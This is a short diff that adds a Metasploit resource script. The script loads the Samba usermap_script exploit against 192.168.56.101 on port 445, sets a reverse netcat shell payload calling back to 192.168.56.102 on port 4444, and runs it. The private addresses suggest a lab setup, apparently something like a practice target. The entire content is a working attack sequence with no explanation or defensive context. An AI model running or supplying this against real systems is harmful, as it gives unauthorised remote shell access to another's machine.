@@ -1,0 +1,7 @@
+use exploit/multi/samba/usermap_script
+set RHOSTS 192.168.56.101
+set RPORT 445
+set PAYLOAD cmd/unix/reverse_netcat
+set LHOST 192.168.56.102
+set LPORT 4444
+run
